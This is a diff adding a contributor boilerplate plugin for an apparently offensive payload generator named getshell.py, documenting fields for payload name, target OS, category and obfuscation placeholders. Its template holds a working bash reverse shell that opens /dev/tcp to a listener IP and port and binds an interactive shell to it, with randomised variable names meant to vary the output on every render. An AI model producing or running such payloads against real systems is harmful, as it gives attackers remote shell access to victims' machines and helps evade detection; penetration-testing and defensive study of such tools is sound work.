@@ -1,0 +1,80 @@
+"""
+BOILERPLATE: Get-Shell Payload Plugin
+======================================
+Copy this file, rename it (e.g. payloads/linux/my_shell.py), fill in the
+fields below, and the loader will discover it automatically on next run.
+
+Naming rules
+------------
+- File must end in .py (this .example file is ignored by the loader).
+- Put Linux payloads under payloads/linux/, Windows under payloads/windows/.
+- One Payload subclass per file.
+
+Full documentation → CONTRIBUTING.md
+"""
+
+from payloads.base import Payload
+
+
+class SampleShell(Payload):
+    # -------------------------------------------------------------------------
+    # REQUIRED — fill every field before submitting a PR
+    # -------------------------------------------------------------------------
+
+    # Unique CLI name: lowercase letters and underscores only.
+    # Users will type:  python getshell.py gen <name> --lport 4444
+    name = "sample_shell"
+
+    # Target OS: "linux", "windows", or "any"
+    os = "linux"
+
+    # Category: "terminal", "web", "staged", or a new label you introduce.
+    category = "terminal"
+
+    # One-sentence description shown in `list` output.
+    description = "Short description shown in the payload catalogue."
+
+    # -------------------------------------------------------------------------
+    # OPTIONAL — configure obfuscation support
+    # -------------------------------------------------------------------------
+
+    # Language key for the junk-code bank in core/obfuscator.py.
+    # Valid values: "bash", "powershell", "python", "cmd"
+    language = "bash"
+
+    # List of placeholder names (WITHOUT the {{ }}) that will be filled with
+    # fresh random identifiers on every render() call.
+    #
+    # Example: vars = ["VAR_SOCK", "VAR_PROC"]
+    # Template usage: {{VAR_SOCK}} and {{VAR_PROC}}
+    # After render:   aB3kQ7  and  zR9mT2  (always unique per run)
+    vars = ["VAR_X", "VAR_Y"]
+
+    # -------------------------------------------------------------------------
+    # REQUIRED — the actual payload template
+    # -------------------------------------------------------------------------
+    # Available placeholders:
+    #   {{LIP}}    → listener IP  (from --lip / -i / auto-detect)
+    #   {{LPORT}}  → listener port (from --lport)
+    #   {{VAR_*}}  → random identifier (declare each name in `vars` above)
+    #
+    # All {{VAR_*}} are replaced BEFORE {{LIP}} / {{LPORT}}.
+    # Every occurrence of the same {{VAR_X}} gets the same value per render.
+    #
+    # Replace the example below with your real payload:
+    template = (
+        "bash -c '{{VAR_X}}=/bin/bash;"
+        " exec 3<>/dev/tcp/{{LIP}}/{{LPORT}};"
+        " ${{VAR_X}} -i <&3 >&3 2>&3'"
+    )
+
+    # -------------------------------------------------------------------------
+    # ADVANCED — override render() for full control (rarely needed)
+    # -------------------------------------------------------------------------
+    # Uncomment and modify only if the base substitution is not sufficient.
+    # Call super().render(...) first if you still want the base logic to run.
+    #
+    # def render(self, lip, lport, obfuscate=False):
+    #     out = super().render(lip, lport, obfuscate)
+    #     # apply extra transformations here
+    #     return out
